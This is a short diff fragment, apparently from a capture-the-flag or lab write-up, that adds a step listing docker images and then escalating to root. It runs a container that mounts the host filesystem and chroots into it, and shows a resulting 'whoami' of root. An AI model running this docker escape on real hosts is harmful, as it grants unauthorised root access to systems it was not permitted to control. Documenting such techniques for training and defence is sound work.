@@ -326,7 +326,19 @@ ubuntu/squid:latest                                         6a097f68bae7        
 
 Ill list the docker images
 
+```python
+┌─[echoes@TaskFlow]──[/]
+└─▶ docker run -v /:/mnt -it node:20-alpine chroot /mnt sh
+sh-5.3# whoami
+root
+sh-5.3# 
+```
 
+I now have access as root
+
+```python
+
+```
 
 
 
